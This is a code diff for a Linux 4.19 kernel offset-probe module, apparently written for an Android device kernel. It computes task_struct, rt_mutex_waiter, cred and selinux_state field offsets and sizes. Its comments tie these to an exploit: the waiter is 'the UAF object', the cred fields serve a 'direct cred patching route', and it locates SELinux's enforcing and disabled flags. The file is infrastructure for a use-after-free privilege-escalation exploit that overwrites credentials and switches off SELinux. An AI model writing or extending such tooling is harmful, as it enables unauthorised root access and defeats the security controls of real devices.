@@ -12,7 +12,38 @@
 #include <linux/sched/rt.h>
 #include <linux/cred.h>
 #include <linux/futex.h>
-#include <linux/selinux.h>
+
+/*
+ * struct rt_mutex_waiter is defined in kernel/locking/rtmutex_common.h
+ * (in-tree only). Verbatim copy, 4.19.157 munch, CONFIG_DEBUG_RT_MUTEXES off:
+ */
+struct probe_rt_mutex_waiter {
+	struct rb_node          tree_entry;
+	struct rb_node          pi_tree_entry;
+	struct task_struct	*task;
+	struct rt_mutex		*lock;
+	int prio;
+	u64 deadline;
+};
+
+/*
+ * struct selinux_state is defined in security/selinux/include/security.h,
+ * which is not on the module include path. Verbatim copy (4.19.157 munch):
+ * layout depends only on the definition + CONFIG_SECURITY_SELINUX_DEVELOP,
+ * both identical between this build and the shipped kernel.
+ */
+struct probe_selinux_state {
+	bool disabled;
+#ifdef CONFIG_SECURITY_SELINUX_DEVELOP
+	bool enforcing;
+#endif
+	bool checkreqprot;
+	bool initialized;
+	bool policycap[6]; /* __POLICYDB_CAPABILITY_MAX = 6 in munch 4.19.157 */
+	bool android_netlink_route;
+	void *avc;
+	void *ss;
+};
 
 #define OFF(sym, type, field) \
 	const unsigned long OFF_##sym __used = offsetof(type, field)
@@ -33,29 +64,28 @@ OFF(task_comm,         struct task_struct, comm);
 OFF(task_pid,          struct task_struct, pid);
 OFF(task_tasks,        struct task_struct, tasks);
 OFF(task_mm,           struct task_struct, mm);
-OFF(task_group_node,   struct task_struct, sched_task_group_node);
 
 /* sched_ext? no — 4.19. sched_info / sched_class anchors used by exploit */
 OFF(task_sched_class,  struct task_struct, sched_class);
 OFF(task_policy,       struct task_struct, policy);
 
 /* rt_mutex_waiter (4.19) */
-OFF(waiter_tree_entry,     struct rt_mutex_waiter, tree_entry);
-OFF(waiter_pi_tree_entry,  struct rt_mutex_waiter, pi_tree_entry);
-OFF(waiter_task,           struct rt_mutex_waiter, task);
-OFF(waiter_lock,           struct rt_mutex_waiter, lock);
-OFF(waiter_prio,           struct rt_mutex_waiter, prio);
-OFF(waiter_deadline,       struct rt_mutex_waiter, deadline);
+OFF(waiter_tree_entry,     struct probe_rt_mutex_waiter, tree_entry);
+OFF(waiter_pi_tree_entry,  struct probe_rt_mutex_waiter, pi_tree_entry);
+OFF(waiter_task,           struct probe_rt_mutex_waiter, task);
+OFF(waiter_lock,           struct probe_rt_mutex_waiter, lock);
+OFF(waiter_prio,           struct probe_rt_mutex_waiter, prio);
+OFF(waiter_deadline,       struct probe_rt_mutex_waiter, deadline);
 
 /* size of the waiter — the UAF object */
-const unsigned long SIZE_rt_mutex_waiter __used = sizeof(struct rt_mutex_waiter);
+const unsigned long SIZE_rt_mutex_waiter __used = sizeof(struct probe_rt_mutex_waiter);
 const unsigned long SIZE_task_struct __used     = sizeof(struct task_struct);
 const unsigned long SIZE_cred __used            = sizeof(struct cred);
 
 /* selinux_state (4.19 struct; enforcing is a bool inside it) */
-OFF(selinux_disabled,   struct selinux_state, disabled);
-OFF(selinux_enforcing,  struct selinux_state, enforcing);
-const unsigned long SIZE_selinux_state __used = sizeof(struct selinux_state);
+OFF(selinux_disabled,   struct probe_selinux_state, disabled);
+OFF(selinux_enforcing,  struct probe_selinux_state, enforcing);
+const unsigned long SIZE_selinux_state __used = sizeof(struct probe_selinux_state);
 
 /* cred fields (for direct cred patching route) */
 OFF(cred_uid,      struct cred, uid);
